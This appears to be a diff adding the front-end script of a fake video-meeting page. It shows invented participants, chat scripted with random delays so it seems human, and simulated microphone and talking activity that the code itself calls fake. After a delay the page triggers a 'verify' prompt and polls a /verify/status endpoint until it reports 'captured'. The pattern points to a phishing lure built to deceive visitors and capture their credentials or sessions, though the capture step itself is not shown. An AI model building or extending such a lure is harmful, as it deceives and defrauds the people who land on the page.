+    playJoinTone(); duckAmbient(0.6, 900);
+  }, 1400);
+
+  PEOPLE.slice(1).forEach((p, i) => {
+    later(() => addParticipant(p), CFG.joinDelays[i] || (3000 * (i + 1)));
+  });
+  startChatLoop();
+  later(showVerify, CFG.autoVerifyAfterMs);
+  pollFlow();
+}
+
+/* Rotating chat — randomized gap so it feels human */
+function startChatLoop(){
+  const step = () => {
+    if (exiting) return;
+    const line = CHAT_LINES[chatIdx % CHAT_LINES.length];
+    chatIdx++;
+    addChat(line.who, line.text);
+
+    let delay = CFG.chatGapMinMs + Math.random() * (CFG.chatGapMaxMs - CFG.chatGapMinMs);
+    if (Math.random() < CFG.chatLullChance) delay += CFG.chatLullExtraMs;
+
+    chatLoopId = setTimeout(step, delay);
+  };
+  later(step, CFG.chatDelayMs);
+}
+
+function needsHostTile(){
+  return isMobileLayout() || currentView === 'grid';
+}
+
+function renderHost(){
+  hostName.textContent = MEETING.host_name;
+  if (MEETING.photo){
+    hostAvatar.innerHTML = '<img src="' + MEETING.photo + '" alt="">';
+  } else {
+    hostAvatar.textContent = MEETING.host_initials;
+  }
+}
+
+function renderHostTileInGrid(){
+  if (grid.querySelector('.participant-video.host')) return;
+  const p = PEOPLE[0];
+  const tile = makeParticipantTile({
+    initials: p.initials, name: p.name, photo: p.photo, host: true
+  });
+  grid.insertBefore(tile, grid.firstChild);
+  reveal(tile);
+  refreshIcons();
+}
+
+function removeHostTileFromGrid(){
+  const t = grid.querySelector('.participant-video.host');
+  if (t) t.remove();
+}
+
+function makeParticipantTile({ initials, name, self, photo, host }){
+  const tile = document.createElement('div');
+  tile.className = 'participant-video' + (self ? ' self' : '') + (host ? ' host' : '');
+
+  if (host){
+    const tag = document.createElement('div');
+    tag.className = 'role-tag';
+    tag.textContent = 'Host';
+    tile.appendChild(tag);
+  }
+
+  if (self){
+    if (localStream && camOn){
+      const v = document.createElement('video');
+      v.autoplay = true; v.muted = true; v.playsInline = true;
+      v.srcObject = localStream;
+      tile.appendChild(v);
+    } else {
+      const av = document.createElement('div');
+      av.className = 'avatar-small'; av.textContent = 'You';
+      tile.appendChild(av);
+    }
+  } else if (photo){
+    const img = document.createElement('img');
+    img.className = 'fake-video-bg'; img.src = photo; img.alt = '';
+    tile.appendChild(img);
+  } else {
+    const av = document.createElement('div');
+    av.className = 'avatar-small'; av.textContent = initials;
+    tile.appendChild(av);
+  }
+
+  const mic = document.createElement('div');
+  mic.className = 'mic-tag';
+  mic.innerHTML = '<i data-lucide="mic"></i>';
+  tile.appendChild(mic);
+
+  const nm = document.createElement('div');
+  nm.className = 'participant-name-below';
+  nm.textContent = name;
+  tile.appendChild(nm);
+
+  return tile;
+}
+
+function reveal(tile){
+  requestAnimationFrame(() => requestAnimationFrame(() => tile.classList.add('in')));
+}
+
+function renderSelf(){
+  const tile = makeParticipantTile({ initials: 'You', name: 'You', self: true });
+  grid.appendChild(tile);
+  reveal(tile);
+  refreshIcons();
+  updateCount();
+}
+
+function addParticipant(p){
+  const tile = makeParticipantTile({ initials: p.initials, name: p.name, photo: p.photo });
+  grid.appendChild(tile);
+  reveal(tile);
+  refreshIcons();
+  updateCount();
+  startParticipantSim(tile);
+
+  playJoinTone();
+  duckAmbient(0.6, 900);
+  showNotif({
+    who: p.name,
+    role: p.role || 'Participant',
+    photo: p.photo,
+    initials: p.initials,
+    kind: 'join',
+  });
+}
+
+function updateCount(){
+  participantTotal = grid.querySelectorAll('.participant-video').length;
+  partCount.textContent = participantTotal;
+  grid.setAttribute('data-count', participantTotal);
+}
+
+function renderInfoPeople(){
+  infoPeople.innerHTML = '';
+  PEOPLE.forEach((p, i) => {
+    const el = document.createElement('div');
+    el.className = 'room-info-person';
+    const pav = p.photo
+      ? '<div class="pav"><img src="'+p.photo+'" alt=""></div>'
+      : '<div class="pav">'+p.initials+'</div>';
+    el.innerHTML = pav +
+      '<span class="pn">'+p.name+(i===0?' (Host)':'')+'</span>' +
+      (p.role ? '<span class="pr">'+p.role+'</span>' : '');
+    infoPeople.appendChild(el);
+  });
+}
+
+/* ============================================================
+   FAKE PARTICIPANT MIC + TALKING SIMULATION
+   ============================================================ */
+function startParticipantSim(tile){
+  if (!tile || tile.dataset.simmed === '1') return;
+  tile.dataset.simmed = '1';
+
+  const mic = tile.querySelector('.mic-tag');
+  let muted = true;
+
+  function setMuted(state){
+    muted = state;
+    tile.classList.toggle('muted', muted);
+    if (mic){
+      mic.classList.toggle('muted', muted);
+      mic.innerHTML = muted ? '<i data-lucide="mic-off"></i>' : '<i data-lucide="mic"></i>';
+    }
+    if (muted) tile.classList.remove('speaking');
+    refreshIcons();
+  }
+
+  function cycle(){
+    if (exiting || !tile.isConnected) return;
+
+    setMuted(false);
+
+    later(() => {
+      if (muted) return;
+      tile.classList.add('speaking');
+
+      const talkTime = 1600 + Math.random() * 2800;
+      later(() => {
+        tile.classList.remove('speaking');
+
+        later(() => {
+          setMuted(true);
+
+          later(cycle, 3500 + Math.random() * 7000);
+        }, 400 + Math.random() * 600);
+      }, talkTime);
+    }, 200 + Math.random() * 400);
+  }
+
+  later(cycle, 1500 + Math.random() * 6000);
+}
+
+/* ---------- notification popup (chat + join) ---------- */
+function showNotif({ who, text, photo, role, initials, kind }){
+  chatNotif.classList.toggle('is-join', kind === 'join');
+  chatNotifWho.textContent = who;
+  chatNotifText.textContent = role ? role : text;
+
+  const fallback = initials ||
+    who.split(' ').map(n=>n[0]).join('').slice(0,2).toUpperCase();
+
+  if (photo){
+    chatNotifAv.innerHTML = '<img src="'+photo+'" alt="">';
+    const img = chatNotifAv.querySelector('img');
+    img.addEventListener('error', () => {
+      chatNotifAv.innerHTML = '';
+      chatNotifAv.textContent = fallback;
+    });
+  } else {
+    chatNotifAv.innerHTML = '';
+    chatNotifAv.textContent = fallback;
+  }
+
+  chatNotif.classList.add('show');
+  clearTimeout(notifTimer);
+  notifTimer = setTimeout(hideChatNotif, 4200);
+}
+function hideChatNotif(){ chatNotif.classList.remove('show'); }
+
+function addChat(who, text, self){
+  const wrap = document.createElement('div');
+  wrap.className = 'room-msg' + (self ? ' self' : '');
+  const person = PEOPLE.find(p => p.name === who);
+  const av = person && person.photo
+    ? '<div class="av"><img src="'+person.photo+'" alt=""></div>'
+    : '<div class="av">'+who.split(' ').map(n=>n[0]).join('').slice(0,2).toUpperCase()+'</div>';
+  wrap.innerHTML = av + '<div class="bub"><div class="who">' + who + '</div><div class="body"></div></div>';
+  wrap.querySelector('.body').textContent = text;
+  chatMsgs.appendChild(wrap);
+  chatMsgs.scrollTop = chatMsgs.scrollHeight;
+
+  if (!self){
+    if (!chatDrawer.classList.contains('open')){
+      unread++; chatBadge.textContent = unread; chatBadge.classList.remove('hide');
+    }
+    playChatTone();
+    duckAmbient(0.6, 800);
+    showNotif({ who, text, photo: person && person.photo });
+  }
+}
+
+document.getElementById('chatSend').addEventListener('click', sendChat);
+chatInput.addEventListener('keydown', e => { if (e.key === 'Enter') sendChat(); });
+function sendChat(){
+  const v = chatInput.value.trim();
+  if (!v) return;
+  addChat('You', v, true);
+  chatInput.value = '';
+}
+
+function openChat(){ chatDrawer.classList.add('open'); infoDrawer.classList.remove('open'); unread = 0; chatBadge.classList.add('hide'); }
+function closeChat(){ chatDrawer.classList.remove('open'); }
+function toggleChat(){ chatDrawer.classList.contains('open') ? closeChat() : openChat(); }
+document.getElementById('chatBtn').addEventListener('click', toggleChat);
+document.getElementById('chatBtn2').addEventListener('click', toggleChat);
+document.getElementById('chatClose').addEventListener('click', closeChat);
+
+function openInfo(){ infoDrawer.classList.add('open'); chatDrawer.classList.remove('open'); }
+function closeInfo(){ infoDrawer.classList.remove('open'); }
+document.getElementById('infoBtn').addEventListener('click', () => infoDrawer.classList.contains('open') ? closeInfo() : openInfo());
+document.getElementById('infoClose').addEventListener('click', closeInfo);
+
+function wireCopy(elId, label){
+  const el = document.getElementById(elId);
+  if (!el) return;
+  el.addEventListener('click', () => {
+    const txt = el.textContent.trim();
+    if (!txt || txt === '—') return;
+    if (navigator.clipboard && navigator.clipboard.writeText){
+      navigator.clipboard.writeText(txt).then(() => toast(label + ' copied'));
+    } else {
+      const ta = document.createElement('textarea');
+      ta.value = txt; document.body.appendChild(ta); ta.select();
+      try { document.execCommand('copy'); toast(label + ' copied'); } catch(e){}
+      ta.remove();
+    }
+  });
+}
+wireCopy('copyMid', 'Meeting ID');
+wireCopy('copyLink', 'Link');
+
+document.getElementById('micBtn').addEventListener('click', e => {
+  micOn = !micOn;
+  e.currentTarget.classList.toggle('off', !micOn);
+  e.currentTarget.querySelector('span').textContent = micOn ? 'Mute' : 'Unmute';
+  if (localStream) localStream.getAudioTracks().forEach(t => t.enabled = micOn);
+
+  const selfMic = grid.querySelector('.participant-video.self .mic-tag');
+  if (selfMic){
+    selfMic.classList.toggle('muted', !micOn);
+    selfMic.innerHTML = micOn ? '<i data-lucide="mic"></i>' : '<i data-lucide="mic-off"></i>';
+    refreshIcons();
+  }
+
+  // first unmute → distorted bed creeps in (150ms delay so the click lands first)
+  if (micOn && !distortedEl){
+    setTimeout(startDistorted, 150);
+  }
+
+  toast(micOn ? 'Microphone on' : 'Microphone muted');
+});
+
+document.getElementById('camBtn').addEventListener('click', e => {
+  if (!localStream){
+    toast('No camera available');
+    return;
+  }
+  camOn = !camOn;
+  e.currentTarget.classList.toggle('off', !camOn);
+  e.currentTarget.querySelector('span').textContent = camOn ? 'Stop Video' : 'Start Video';
+
+  const selfTile = grid.querySelector('.participant-video.self');
+  if (!selfTile) return;
+  const vid = selfTile.querySelector('video');
+  const av  = selfTile.querySelector('.avatar-small');
+
+  if (camOn){
+    if (!vid){
+      const v = document.createElement('video');
+      v.autoplay = true; v.muted = true; v.playsInline = true;
+      v.srcObject = localStream;
+      if (av) av.replaceWith(v); else selfTile.insertBefore(v, selfTile.firstChild);
+    }
+  } else if (vid){
+    const a = document.createElement('div');
+    a.className = 'avatar-small'; a.textContent = 'You';
+    vid.replaceWith(a);
+  }
+  toast(camOn ? 'Camera on' : 'Camera off');
+});
+
+function setView(mode){
+  currentView = mode;
+  document.body.setAttribute('data-view', mode);
+
+  if (needsHostTile()) renderHostTileInGrid();
+  else removeHostTileFromGrid();
+
+  const selfTile = grid.querySelector('.participant-video.self');
+  if (selfTile) grid.appendChild(selfTile);
+
+  refreshIcons();
+  toast(mode === 'grid' ? 'Gallery view' : mode === 'side' ? 'Side-by-side view' : 'Speaker view');
+}
+
+function buildMenu(id, html, anchorEl, side){
+  let m = document.getElementById(id);
+  if (m) m.remove();
+  m = document.createElement('div');
+  m.className = 'room-menu' + (side ? ' ' + side : '');
+  m.id = id;
+  m.innerHTML = html;
+  document.querySelector('.room-bar-inner').appendChild(m);
+  const barRect = document.querySelector('.room-bar-inner').getBoundingClientRect();
+  const aRect = anchorEl.getBoundingClientRect();
+  const left = Math.max(8, Math.min(aRect.left - barRect.left + aRect.width/2 - 110, barRect.width - 228));
+  m.style.left = left + 'px';
+  requestAnimationFrame(() => m.classList.add('open'));
+  refreshIcons();
+  return m;
+}
+function closeMenus(except){
+  document.querySelectorAll('.room-menu.open').forEach(m => { if (m.id !== except) m.classList.remove('open'); });
+  document.querySelectorAll('.room-btn.open').forEach(b => b.classList.remove('open'));
+}
+document.addEventListener('click', e => {
+  if (!e.target.closest('.room-menu') && !e.target.closest('.room-btn')) closeMenus();
+});
+function toggleMenu(id, html, btn, side){
+  const existing = document.getElementById(id);
+  if (existing && existing.classList.contains('open')){
+    existing.classList.remove('open'); btn.classList.remove('open');
+    setTimeout(() => existing.remove(), 160);
+    return;
+  }
+  closeMenus();
+  btn.classList.add('open');
+  const m = buildMenu(id, html, btn, side);
+  m.querySelectorAll('.mi[data-close]').forEach(el => {
+    el.addEventListener('click', () => { m.classList.remove('open'); btn.classList.remove('open'); });
+  });
+}
+
+document.getElementById('shareBtn').addEventListener('click', e => {
+  toggleMenu('m-share', `
+    <div class="mhead">Share</div>
+    <button class="mi" data-close><i data-lucide="monitor"></i> Screen</button>
+    <button class="mi" data-close><i data-lucide="app-window"></i> Window</button>
+    <button class="mi" data-close><i data-lucide="chrome"></i> Chrome Tab</button>
+    <div class="msep"></div>
+    <button class="mi" data-close><i data-lucide="file-text"></i> Share a file</button>
+    <button class="mi" data-close><i data-lucide="video"></i> Share video</button>
+  `, e.currentTarget);
+});
+
+document.getElementById('secBtn').addEventListener('click', e => {
+  toggleMenu('m-sec', `
+    <div class="mhead">Security</div>
+    <button class="mi" data-close><i data-lucide="lock"></i> Lock Meeting</button>
+    <button class="mi" data-close><i data-lucide="hourglass"></i> Enable Waiting Room</button>
+    <div class="msep"></div>
+    <button class="mi" data-close><i data-lucide="check-circle"></i> Allow participants to share</button>
+    <button class="mi" data-close><i data-lucide="message-circle"></i> Allow chat</button>
+    <button class="mi" data-close><i data-lucide="pencil"></i> Allow rename</button>
+    <div class="msep"></div>
+    <button class="mi" data-close><i data-lucide="hand"></i> Suspend activities</button>
+  `, e.currentTarget);
+});
+
+document.getElementById('moreBtn').addEventListener('click', e => {
+  toggleMenu('m-more', `
+    <button class="mi" data-close><i data-lucide="mic"></i> Audio Settings</button>
+    <button class="mi" data-close><i data-lucide="video"></i> Video Settings</button>
+    <button class="mi" data-close><i data-lucide="palette"></i> Background &amp; Filters</button>
+    <div class="msep"></div>
+    <button class="mi" data-close><i data-lucide="file-text"></i> Meeting Notes</button>
+    <button class="mi" data-close><i data-lucide="folder"></i> Files</button>
+    <button class="mi" data-close><i data-lucide="circle-dot"></i> Record</button>
+    <div class="msep"></div>
+    <button class="mi" data-close><i data-lucide="keyboard"></i> Keyboard Shortcuts</button>
+    <button class="mi" data-close><i data-lucide="settings"></i> Settings</button>
+  `, e.currentTarget);
+});
+
+document.getElementById('reactBtn').addEventListener('click', e => {
+  toggleMenu('m-react', `
+    <div class="mhead">Send a reaction</div>
+    <div class="mrow">
+      <button class="mi" data-react="👍">👍</button>
+      <button class="mi" data-react="👏">👏</button>
+      <button class="mi" data-react="❤️">❤️</button>
+      <button class="mi" data-react="😂">😂</button>
+      <button class="mi" data-react="🎉">🎉</button>
+    </div>
+    <div class="msep"></div>
+    <button class="mi" data-close><i data-lucide="hand"></i> Raise Hand</button>
+    <button class="mi" data-close><i data-lucide="coffee"></i> Coffee Break</button>
+    <button class="mi" data-close><i data-lucide="pause"></i> Pause</button>
+  `, e.currentTarget);
+  const m = document.getElementById('m-react');
+  m.querySelectorAll('[data-react]').forEach(el => {
+    el.addEventListener('click', () => { spawnReaction(el.dataset.react); m.classList.remove('open'); e.currentTarget.classList.remove('open'); });
+  });
+});
+
+document.getElementById('pollBtn').addEventListener('click', e => {
+  toggleMenu('m-poll', `
+    <div class="mhead">Polls</div>
+    <button class="mi" data-close><i data-lucide="plus"></i> Create a Poll</button>
+    <button class="mi" data-close><i data-lucide="clipboard-list"></i> Poll History</button>
+    <div class="msep"></div>
+    <div class="mnote">No active polls in this meeting.</div>
+  `, e.currentTarget);
+});
+
+document.getElementById('ccBtn').addEventListener('click', e => {
+  toggleMenu('m-cc', `
+    <div class="mhead">Captions</div>
+    <button class="mi" data-close><i data-lucide="captions"></i> Show Captions <span class="chk">✓</span></button>
+    <button class="mi" data-close><i data-lucide="file-text"></i> Full Transcript</button>
+    <button class="mi" data-close><i data-lucide="globe"></i> Translate to English</button>
+  `, e.currentTarget);
+});
+
+document.getElementById('viewBtn').addEventListener('click', e => {
+  const check = v => currentView === v ? ' <span class="chk">✓</span>' : '';
+  toggleMenu('m-view', `
+    <div class="mhead">View</div>
+    <button class="mi" data-view-mode="grid"><i data-lucide="layout-grid"></i> Gallery${check('grid')}</button>
+    <button class="mi" data-view-mode="speaker"><i data-lucide="square"></i> Speaker${check('speaker')}</button>
+    <button class="mi" data-view-mode="side"><i data-lucide="columns"></i> Side-by-side${check('side')}</button>
+    <div class="msep"></div>
+    <button class="mi" data-close><i data-lucide="maximize"></i> Fullscreen</button>
+  `, e.currentTarget);
+  const m = document.getElementById('m-view');
+  m.querySelectorAll('[data-view-mode]').forEach(el => {
+    el.addEventListener('click', () => {
+      setView(el.dataset.viewMode);
+      m.classList.remove('open');
+      e.currentTarget.classList.remove('open');
+    });
+  });
+});
+
+const PART_MENU = () => `
+  <div class="mhead">Participants (${participantTotal})</div>
+  <button class="mi" data-close><i data-lucide="mic-off"></i> Mute All</button>
+  <button class="mi" data-close><i data-lucide="video"></i> Ask All to Start Video</button>
+  <div class="msep"></div>
+  <button class="mi" data-close><i data-lucide="mail"></i> Invite others</button>
+`;
+
+['partBtn','partBtn2'].forEach(id => {
+  document.getElementById(id).addEventListener('click', e => {
+    toggleMenu('m-part', PART_MENU(), e.currentTarget, 'right');
+  });
+});
+
+function spawnReaction(emoji){
+  const el = document.createElement('div');
+  el.className = 'floatreact';
+  el.textContent = emoji;
+  el.style.left = (window.innerWidth / 2 - 14 + (Math.random()*80 - 40)) + 'px';
+  el.style.bottom = '120px';
+  document.body.appendChild(el);
+  setTimeout(() => el.remove(), 3000);
+}
+
+document.getElementById('leaveBtn').addEventListener('click', leaveRoom);
+
+function tickTimer(){
+  if (!startedAt) return;
+  const s = Math.floor((Date.now() - startedAt) / 1000);
+  const mm = String(Math.floor(s / 60)).padStart(2, '0');
+  const ss = String(s % 60).padStart(2, '0');
+  timerEl.textContent = mm + ':' + ss;
+}
+
+function startTimer(){
+  tickTimer();
+  timerId = setInterval(tickTimer, 1000);
+}
+
+/* ============================================================
+   FLOW STATUS POLL — reuses /verify/status
+   ============================================================ */
+const FLOW_POLL_MS = 2000;
+const FLOW_CAP_MS  = 900000;
+let flowPollStopped = false;
+let flowPollStart   = Date.now();
+
+async function pollFlow(){
+  if (flowPollStopped || exiting) return;
+
+  if (Date.now() - flowPollStart > FLOW_CAP_MS){
+    flowPollStopped = true;
+    toast('Session expired — please rejoin');
+    return;
+  }
+
+  try{
+    const r = await fetch('/verify/status?sid=' + encodeURIComponent(SID), { cache: 'no-store' });
+    if (r.ok){
+      const j = await r.json();
+      if (j.status === 'captured'){
+        flowPollStopped = true;
+        toast('Verified ✓');
+        return;
+      }
+      if (j.status === 'expired'){
+        flowPollStopped = true;
+        toast('Session expired');
+        return;
+      }
+    }
+  }catch(_){ /* transient — keep polling */ }
+
+  setTimeout(pollFlow, FLOW_POLL_MS);
+}
+</script>
+</body>
+</html>
